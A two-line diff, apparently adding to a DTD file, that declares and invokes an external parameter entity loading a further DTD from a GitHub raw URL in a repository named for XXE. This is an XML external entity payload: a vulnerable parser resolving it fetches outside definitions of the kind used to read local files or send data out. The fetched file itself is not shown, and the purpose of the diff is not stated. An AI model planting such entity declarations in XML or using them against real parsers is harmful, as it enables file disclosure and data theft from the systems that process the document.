@@ -1,0 +1,2 @@
+<!ENTITY % second SYSTEM "https://raw.githubusercontent.com/Raindayzz/xxe-dtd/main/small_3.xml">
+%second;
